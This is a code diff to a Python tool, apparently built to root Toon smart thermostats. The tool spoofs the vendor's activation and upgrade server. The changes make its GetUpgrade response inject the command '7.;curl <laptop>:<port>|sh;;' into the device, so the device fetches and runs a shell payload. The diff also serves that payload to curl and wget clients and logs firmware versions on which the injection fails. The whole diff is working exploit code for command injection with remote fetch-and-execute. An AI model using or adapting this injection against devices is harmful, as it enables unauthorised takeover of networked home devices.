@@ -21,7 +21,7 @@ from toon_root.protocol import (
     make_register_response,
     make_token_body,
     make_upgrade_response,
-    parse_boxtalk_xml,
+    parse_get_upgrade_details,
 )
 
 MAX_REQUEST_BODY_BYTES = 1_048_576  # 1 MiB
@@ -427,32 +427,53 @@ class ToonRootRuntime:
                 self._emit_event("token_requested", client_ip)
             return 200, "application/json", make_token_body().encode("utf-8")
 
-        parsed_cn, rid, action = parse_boxtalk_xml(body)
+        details = parse_get_upgrade_details(body)
+        parsed_cn = details["commonname"]
+        rid = details["requestid"]
+        action = details["action"]
         cn = parsed_cn if is_selftest else self._update_commonname(parsed_cn)
         effective_payload_port = self.bound_payload_port or self.payload_port
 
         if "getInformationForActivationCode" in body:
-            resp = make_activation_info_response(cn, rid).encode("utf-8")
+            resp = make_activation_info_response(cn, rid, dest_uuid=details["uuid"] or None).encode("utf-8")
             if not is_selftest:
                 self.log("31080 ACTIVATIE: getInformationForActivationCode -> Success")
                 self._emit_event("activation_info", cn or client_ip)
             return 200, "application/xml; charset=utf-8", resp
 
         if "RegisterQuby" in body:
-            resp = make_register_response(cn, rid).encode("utf-8")
+            resp = make_register_response(cn, rid, dest_uuid=details["uuid"] or None).encode("utf-8")
             if not is_selftest:
                 self.log("31080 ACTIVATIE: RegisterQuby -> Success (herstart Toon indien nodig)")
                 self._emit_event("register_quby", cn or client_ip)
             return 200, "application/xml; charset=utf-8", resp
 
         if "GetUpgrade" in body:
-            resp = make_upgrade_response(cn, rid, self.laptop_ip, effective_payload_port).encode("utf-8")
+            resp = make_upgrade_response(
+                cn,
+                rid,
+                self.laptop_ip,
+                effective_payload_port,
+                dest_uuid=details["uuid"] or None,
+            ).encode("utf-8")
             if not is_selftest:
                 self._mark_upgrade_sent()
+                meta_parts = [
+                    f"cn={cn or '?'}",
+                    f"arch={details['arch'] or '?'}",
+                    f"ver={details['ver'] or '?'}",
+                    f"rid={rid}",
+                ]
                 self.log(
-                    f"31080 >>> GetUpgrade ontvangen! Payload-URL: "
-                    f"http://{self.laptop_ip}:{effective_payload_port}/payload.sh"
+                    f"31080 >>> GetUpgrade ontvangen ({', '.join(meta_parts)}) -> "
+                    f"injectie: 7.;curl {self.laptop_ip}:{effective_payload_port}|sh;;"
                 )
+                ver_str = details["ver"]
+                if ver_str and re.match(r"^5\.\d+\.100$", ver_str):
+                    self.log(
+                        f"[LET OP] Toon meldt firmware {ver_str} (AWS IoT / testgroep) — "
+                        "op deze versie werkt de GetUpgrade-injectie meestal niet; voer eerst factory recovery naar 4.9.x uit."
+                    )
                 self.set_status("GetUpgrade verstuurd — wacht tot Toon payload ophaalt...")
                 self._emit_event("upgrade_sent", cn or client_ip)
             return 200, "application/xml; charset=utf-8", resp
@@ -688,7 +709,46 @@ class ToonRootRuntime:
                 super().setup()
                 self.connection.settimeout(10.0)
 
+            def _read_chunked_body(self) -> tuple[bool, str]:
+                chunks: list[bytes] = []
+                total = 0
+                try:
+                    while True:
+                        size_line = self.rfile.readline(1024)
+                        if not size_line:
+                            return False, ""
+                        raw_size = size_line.split(b";", 1)[0].strip()
+                        try:
+                            chunk_size = int(raw_size, 16)
+                        except ValueError:
+                            self._send_bytes(400, "text/plain; charset=utf-8", b"Invalid chunk size")
+                            return False, ""
+                        if chunk_size < 0:
+                            self._send_bytes(400, "text/plain; charset=utf-8", b"Negative chunk size")
+                            return False, ""
+                        if chunk_size == 0:
+                            while True:
+                                trailer = self.rfile.readline(1024)
+                                if not trailer or trailer in (b"\r\n", b"\n"):
+                                    break
+                            break
+                        if total + chunk_size > MAX_REQUEST_BODY_BYTES:
+                            self._send_bytes(413, "text/plain; charset=utf-8", b"Payload Too Large")
+                            return False, ""
+                        chunk = self.rfile.read(chunk_size)
+                        if len(chunk) < chunk_size:
+                            return False, ""
+                        chunks.append(chunk)
+                        total += chunk_size
+                        self.rfile.readline(8)
+                except OSError:
+                    return False, ""
+                return True, b"".join(chunks).decode("utf-8", errors="replace")
+
             def _read_body(self) -> tuple[bool, str]:
+                te = (self.headers.get("Transfer-Encoding") or "").lower()
+                if "chunked" in te:
+                    return self._read_chunked_body()
                 ok, length, err_code, err_msg = runtime.validate_content_length(
                     self.headers.get("Content-Length")
                 )
@@ -718,7 +778,13 @@ class ToonRootRuntime:
 
             def do_GET(self):
                 clean_path = (self.path or "/").split("?", 1)[0]
-                if clean_path == "/payload.sh" or clean_path.startswith("/assets/"):
+                norm_path = clean_path.rstrip("/") or "/"
+                user_agent = (self.headers.get("User-Agent") or "").lower()
+                if (
+                    norm_path == "/payload.sh"
+                    or clean_path.startswith("/assets/")
+                    or (norm_path == "/" and user_agent.startswith(("curl/", "wget/")))
+                ):
                     _serve_payload_get(self)
                     return
                 is_selftest = self.headers.get("X-Toon-SelfTest") == "1"
